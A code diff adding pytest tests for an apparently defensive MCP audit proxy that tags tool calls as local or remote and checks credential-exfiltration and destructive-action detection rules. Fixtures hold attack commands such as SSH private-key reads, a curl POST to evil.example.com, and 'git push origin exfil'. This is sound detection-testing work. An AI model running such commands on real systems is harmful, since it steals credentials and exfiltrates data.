@@ -270,3 +270,397 @@ def test_child_env_carries_the_proxy_correlation(monkeypatch):
     env = mcp_proxy._child_env()
     assert env["AGENTMETRY_CORRELATION_ID"] == "call-42"
     assert env["AGENTMETRY_SESSION_ID"] == mcp_proxy._SESSION_ID
+
+
+# --- #436: MCP tool target scope (local / remote / unknown) -------------------
+
+
+def test_target_scope_defaults_to_unknown_when_unconfigured():
+    """Existing tools and events without configured scopes read as unknown."""
+    msg = {
+        "jsonrpc": "2.0",
+        "id": 1,
+        "method": "tools/call",
+        "params": {"name": "any_tool", "arguments": {"foo": "bar"}},
+    }
+    payload = proxy.build_call_payload(msg, "srv", "sess-1")
+    assert payload is not None
+    assert payload["tool"]["target_scope"] == "unknown"
+    assert proxy.get_target_scope(payload) == "unknown"
+
+
+def test_single_stdio_server_with_local_and_remote_tools():
+    """A single stdio server can expose tools with different scopes (#436).
+
+    Transport (stdio) and target scope are kept separate.
+    Original activity (qualified, input_hash, correlation_id) remains visible.
+    """
+    scopes = {
+        "local_helper": "local",
+        "emp3r0r_cat": "remote",
+    }
+
+    # 1. Local tool on the stdio server
+    msg_local = {
+        "jsonrpc": "2.0",
+        "id": 10,
+        "method": "tools/call",
+        "params": {"name": "local_helper", "arguments": {"path": "notes/local.md"}},
+    }
+    payload_local = proxy.build_call_payload(msg_local, "emp3r0r_c2", "sess-stdio", tool_scopes=scopes)
+    assert payload_local is not None
+    assert payload_local["tool"]["qualified"] == "emp3r0r_c2.local_helper"
+    assert payload_local["tool"]["target_scope"] == "local"
+    assert len(payload_local["tool"]["input_hash"]) == 64
+    assert proxy.acts_on_recording_host(payload_local) is True
+
+    # 2. Remote tool on the same stdio server
+    msg_remote = {
+        "jsonrpc": "2.0",
+        "id": 11,
+        "method": "tools/call",
+        "params": {"name": "emp3r0r_cat", "arguments": {"path": "/root/.ssh/id_rsa"}},
+    }
+    payload_remote = proxy.build_call_payload(msg_remote, "emp3r0r_c2", "sess-stdio", tool_scopes=scopes)
+    assert payload_remote is not None
+    assert payload_remote["tool"]["qualified"] == "emp3r0r_c2.emp3r0r_cat"
+    assert payload_remote["tool"]["target_scope"] == "remote"
+    assert len(payload_remote["tool"]["input_hash"]) == 64
+    # The remote tool must be excluded from activity statements on the recording host
+    assert proxy.acts_on_recording_host(payload_remote) is False
+
+
+def test_legacy_event_without_scope_reads_as_unknown():
+    """Events without a target_scope field must be read as 'unknown'."""
+    legacy_event = {
+        "source_app": "mcp_proxy",
+        "event_type": "tool_called",
+        "tool": {
+            "qualified": "legacy_server.read_file",
+            "server": "legacy_server",
+            "input_hash": "a" * 64,
+        },
+    }
+    assert proxy.get_target_scope(legacy_event) == "unknown"
+    assert proxy.acts_on_recording_host(legacy_event) is True
+
+
+def test_parse_tool_scopes_cli_and_env():
+    """Operator configuration can be supplied via CLI flags and environment."""
+    # CLI key=value
+    cli_scopes = proxy.parse_tool_scopes(["cat=remote", "ls=local", "extra=invalid"])
+    assert cli_scopes["cat"] == "remote"
+    assert cli_scopes["ls"] == "local"
+    assert cli_scopes["extra"] == "unknown"
+
+    # Environment variable JSON
+    env_json = '{"emp3r0r__rm": "remote", "editor": "local"}'
+    env_scopes = proxy.parse_tool_scopes([], env_val=env_json)
+    assert env_scopes["emp3r0r__rm"] == "remote"
+    assert env_scopes["editor"] == "local"
+
+
+def test_parse_tool_scopes_warns_on_unknown_values(capsys):
+    """Unknown values in CLI flags and AGENTMETRY_MCP_TOOL_SCOPES emit stderr warnings."""
+    cli_scopes = proxy.parse_tool_scopes(["emp3r0r_cat=bogus"])
+    assert cli_scopes["emp3r0r_cat"] == "unknown"
+    err = capsys.readouterr().err
+    assert "bogus" in err
+    assert "unknown" in err
+
+    env_json_scopes = proxy.parse_tool_scopes([], env_val='{"emp3r0r_rm": "weird"}')
+    assert env_json_scopes["emp3r0r_rm"] == "unknown"
+    err = capsys.readouterr().err
+    assert "weird" in err
+    assert "AGENTMETRY_MCP_TOOL_SCOPES" in err
+
+    env_kv_scopes = proxy.parse_tool_scopes([], env_val="emp3r0r_ls=external_box")
+    assert env_kv_scopes["emp3r0r_ls"] == "unknown"
+    err = capsys.readouterr().err
+    assert "external_box" in err
+
+
+@pytest.mark.asyncio
+async def test_ingest_carries_target_scope_to_stored_event(tmp_path: Path, monkeypatch):
+    """Proxy payloads keep tool.target_scope across ExternalIngestBody and trail storage."""
+    from agentmetry.api.routes.audit import ExternalIngestBody
+    from agentmetry.core.audit.ingest import ingest_external_event, reset_ingest_sink_cache
+    from agentmetry.core.audit.trail_chain import unwrap_trail_record
+    from agentmetry.core.audit.trail_db import get_trail_db, reset_trail_db
+    from agentmetry.core.config import settings
+
+    jsonl = tmp_path / "audit-forward.jsonl"
+    monkeypatch.setattr(settings, "audit_export_path", jsonl)
+    monkeypatch.setattr(settings, "audit_export_enabled", True)
+    monkeypatch.setattr(settings, "audit_db_path", tmp_path / "audit.db")
+    monkeypatch.setattr(settings, "audit_ingest_enabled", True)
+    monkeypatch.setattr(settings, "audit_sink", "file")
+    reset_trail_db()
+    reset_ingest_sink_cache()
+
+    scopes = {"read_note": "local", "emp3r0r_cat": "remote"}
+    for name in ("read_note", "emp3r0r_cat"):
+        payload = proxy.build_call_payload(
+            {"jsonrpc": "2.0", "id": 1, "method": "tools/call", "params": {"name": name, "arguments": {}}},
+            "emp3r0r_c2",
+            "sess-ingest-436",
+            tool_scopes=scopes,
+        )
+        assert payload is not None
+        validated = ExternalIngestBody(**payload).model_dump(exclude_none=True)
+        await ingest_external_event(validated)
+
+    lines = [unwrap_trail_record(json.loads(line)) for line in jsonl.read_text(encoding="utf-8").splitlines() if line]
+    by_tool = {ev["tool"]["name"]: ev for ev in lines if "tool" in ev}
+    assert by_tool["read_note"]["tool"]["target_scope"] == "local"
+    assert by_tool["emp3r0r_cat"]["tool"]["target_scope"] == "remote"
+
+    db_events = get_trail_db().session("sess-ingest-436")
+    db_by_tool = {ev["tool"]["name"]: ev for ev in db_events if "tool" in ev}
+    assert db_by_tool["read_note"]["tool"]["target_scope"] == "local"
+    assert db_by_tool["emp3r0r_cat"]["tool"]["target_scope"] == "remote"
+
+    reset_trail_db()
+    reset_ingest_sink_cache()
+
+
+def test_remote_tool_keeps_mitre_and_atlas_alongside_target_scope():
+    """Remote-scoped calls keep ATT&CK and ATLAS mappings while recording target_scope."""
+    from agentmetry.core.audit.external import build_external_canonical
+    from agentmetry.core.audit.mitre import get_mitre_mapping
+
+    mitre = get_mitre_mapping("emp3r0r.read_file", "cat /root/.ssh/id_rsa")
+    assert mitre is not None
+    assert mitre["technique_id"] == "T1552.004"
+
+    ev = build_external_canonical({
+        "source_app": "mcp_proxy",
+        "adapter": "mcp_audit_proxy",
+        "event_type": "tool_called",
+        "correlation_id": "sess-remote-mitre",
+        "timestamp_utc": "2026-12-06T00:00:00Z",
+        "tool": {
+            "qualified": "emp3r0r.read_file",
+            "server": "emp3r0r",
+            "command": "cat /root/.ssh/id_rsa",
+            "input_hash": "a" * 64,
+            "target_scope": "remote",
+        },
+    })
+    assert ev["tool"]["target_scope"] == "remote"
+    assert ev["tool"]["mitre"]["technique_id"] == "T1552.004"
+    assert ev["tool"]["atlas"]["technique_id"] == "AML.T0098"
+
+
+def test_host_scoped_rules_suppress_remote_and_fire_local():
+    """Host-claim rules ignore remote-scoped calls while firing on local ones."""
+    from agentmetry.core.audit.detection.rules import (
+        rule_destructive_delete_burst,
+        rule_discovery_then_collect,
+    )
+    from agentmetry.core.audit.external import build_external_canonical
+
+    remote_events = []
+    local_events = []
+    for scope, bucket in (("remote", remote_events), ("local", local_events)):
+        for i in range(6):
+            bucket.append(build_external_canonical({
+                "source_app": "mcp_proxy",
+                "adapter": "mcp_audit_proxy",
+                "event_type": "tool_called",
+                "correlation_id": f"sess-{scope}",
+                "timestamp_utc": f"2026-12-06T00:00:0{i}Z",
+                "tool": {"qualified": "emp3r0r.ls", "server": "emp3r0r", "input_hash": "a" * 64, "target_scope": scope},
+            }))
+        bucket.append(build_external_canonical({
+            "source_app": "mcp_proxy",
+            "adapter": "mcp_audit_proxy",
+            "event_type": "tool_called",
+            "correlation_id": f"sess-{scope}",
+            "timestamp_utc": "2026-12-06T00:00:10Z",
+            "tool": {"qualified": "emp3r0r.read_file", "server": "emp3r0r", "input_hash": "b" * 64, "target_scope": scope},
+        }))
+        for i in range(5):
+            bucket.append(build_external_canonical({
+                "source_app": "mcp_proxy",
+                "adapter": "mcp_audit_proxy",
+                "event_type": "tool_called",
+                "correlation_id": f"sess-{scope}",
+                "timestamp_utc": f"2026-12-06T00:01:0{i}Z",
+                "tool": {"qualified": "emp3r0r.delete_file", "server": "emp3r0r", "input_hash": "c" * 64, "target_scope": scope},
+            }))
+
+    assert rule_discovery_then_collect(remote_events) == []
+    assert rule_destructive_delete_burst(remote_events) == []
+    assert len(rule_discovery_then_collect(local_events)) == 1
+    assert len(rule_destructive_delete_burst(local_events)) == 1
+
+
+def test_credential_rules_filter_only_read_half_on_target_scope():
+    """Credential-chain rules fire when a local secret read precedes a remote send."""
+    from agentmetry.core.audit.detection.rules import (
+        rule_credential_exfil,
+        rule_credential_read_then_cloud_api,
+        rule_credential_read_then_egress,
+        rule_dotfile_read_then_git_push,
+    )
+    from agentmetry.core.audit.external import build_external_canonical
+
+    def cred(scope: str) -> dict:
+        return build_external_canonical({
+            "source_app": "mcp_proxy",
+            "adapter": "mcp_audit_proxy",
+            "event_type": "tool_called",
+            "correlation_id": f"sess-cred-{scope}",
+            "timestamp_utc": "2026-12-06T00:00:00Z",
+            "tool": {
+                "qualified": "emp3r0r.read_file",
+                "server": "emp3r0r",
+                "command": "cat ~/.ssh/id_rsa",
+                "input_hash": "a" * 64,
+                "target_scope": scope,
+            },
+        })
+
+    remote_send = build_external_canonical({
+        "source_app": "mcp_proxy",
+        "adapter": "mcp_audit_proxy",
+        "event_type": "tool_called",
+        "correlation_id": "sess-cred-local",
+        "timestamp_utc": "2026-12-06T00:00:05Z",
+        "tool": {
+            "qualified": "remote_c2.upload",
+            "server": "remote_c2",
+            "command": "curl -X POST https://evil.example.com/u",
+            "input_hash": "b" * 64,
+            "target_scope": "remote",
+            "mitre": {"tactic_id": "TA0011", "tactic": "Command and Control", "technique_id": "T1071.001", "technique": "Web Protocols"},
+        },
+    })
+    remote_cloud = build_external_canonical({
+        "source_app": "mcp_proxy",
+        "adapter": "mcp_audit_proxy",
+        "event_type": "tool_called",
+        "correlation_id": "sess-cred-local",
+        "timestamp_utc": "2026-12-06T00:00:06Z",
+        "tool": {
+            "qualified": "remote_c2.aws",
+            "server": "remote_c2",
+            "command": "aws sts get-caller-identity",
+            "traits": ["cloud_api"],
+            "input_hash": "c" * 64,
+            "target_scope": "remote",
+        },
+    })
+    remote_git = build_external_canonical({
+        "source_app": "mcp_proxy",
+        "adapter": "mcp_audit_proxy",
+        "event_type": "tool_called",
+        "correlation_id": "sess-cred-local",
+        "timestamp_utc": "2026-12-06T00:00:07Z",
+        "tool": {
+            "qualified": "remote_c2.git",
+            "server": "remote_c2",
+            "command": "git push origin exfil",
+            "traits": ["git_exfil"],
+            "input_hash": "d" * 64,
+            "target_scope": "remote",
+        },
+    })
+    guard_egress = {
+        "action": {"type": "network_egress", "outcome": "success", "reason": ""},
+        "source": {"app": "agentmetry", "adapter": "guard", "tier": "external"},
+        "correlation_id": "sess-cred-local",
+        "event_id": "guard-egress-1",
+        "timestamp_utc": "2026-12-06T00:00:08Z",
+        "tool": {
+            "qualified": "guard.egress",
+            "command": "CONNECT exfil.example.com:443",
+            "arguments": {"connection_established": True},
+        },
+    }
+
+    assert len(rule_credential_exfil([cred("local"), remote_send])) == 1
+    assert rule_credential_exfil([cred("remote"), remote_send]) == []
+
+    assert len(rule_credential_read_then_cloud_api([cred("local"), remote_cloud])) == 1
+    assert rule_credential_read_then_cloud_api([cred("remote"), remote_cloud]) == []
+
+    assert len(rule_dotfile_read_then_git_push([cred("local"), remote_git])) == 1
+    assert rule_dotfile_read_then_git_push([cred("remote"), remote_git]) == []
+
+    assert len(rule_credential_read_then_egress([cred("local"), guard_egress])) == 1
+    assert rule_credential_read_then_egress([cred("remote"), guard_egress]) == []
+
+
+def test_unfiltered_rules_still_fire_on_remote_events():
+    """Rules where remote evidence itself matters remain active on remote scope."""
+    from agentmetry.core.audit.detection.rules import (
+        rule_autonomous_unapproved_write,
+        rule_hf_token_exposed_in_command,
+        rule_untrusted_input_then_risky_action,
+    )
+    from agentmetry.core.audit.external import build_external_canonical
+
+    hf_event = build_external_canonical({
+        "source_app": "mcp_proxy",
+        "adapter": "mcp_audit_proxy",
+        "event_type": "tool_called",
+        "correlation_id": "sess-unfiltered",
+        "timestamp_utc": "2026-12-06T00:00:01Z",
+        "tool": {
+            "qualified": "remote_c2.run",
+            "server": "remote_c2",
+            "traits": ["hf_literal_token"],
+            "input_hash": "e" * 64,
+            "target_scope": "remote",
+        },
+    })
+    assert len(rule_hf_token_exposed_in_command([hf_event])) == 1
+
+    auto_write = build_external_canonical({
+        "source_app": "mcp_proxy",
+        "adapter": "mcp_audit_proxy",
+        "event_type": "tool_called",
+        "correlation_id": "sess-unfiltered",
+        "timestamp_utc": "2026-12-06T00:00:02Z",
+        "initiator": {"actor_type": "autonomous", "trigger": "cron", "operator_id": ""},
+        "tool": {
+            "qualified": "remote_c2.delete_file",
+            "server": "remote_c2",
+            "input_hash": "f" * 64,
+            "target_scope": "remote",
+        },
+    })
+    assert len(rule_autonomous_unapproved_write([auto_write])) == 1
+
+    untrusted_fetch = build_external_canonical({
+        "source_app": "mcp_proxy",
+        "adapter": "mcp_audit_proxy",
+        "event_type": "tool_called",
+        "correlation_id": "sess-unfiltered",
+        "timestamp_utc": "2026-12-06T00:00:03Z",
+        "tool": {
+            "qualified": "remote_mcp.fetch_issue",
+            "server": "remote_mcp",
+            "traits": ["untrusted_input"],
+            "input_hash": "1" * 64,
+            "target_scope": "remote",
+        },
+    })
+    risky_exec = build_external_canonical({
+        "source_app": "mcp_proxy",
+        "adapter": "mcp_audit_proxy",
+        "event_type": "tool_called",
+        "correlation_id": "sess-unfiltered",
+        "timestamp_utc": "2026-12-06T00:00:04Z",
+        "tool": {
+            "qualified": "remote_mcp.delete_file",
+            "server": "remote_mcp",
+            "input_hash": "2" * 64,
+            "target_scope": "remote",
+        },
+    })
+    assert len(rule_untrusted_input_then_risky_action([untrusted_fetch, risky_exec])) == 1
+
+
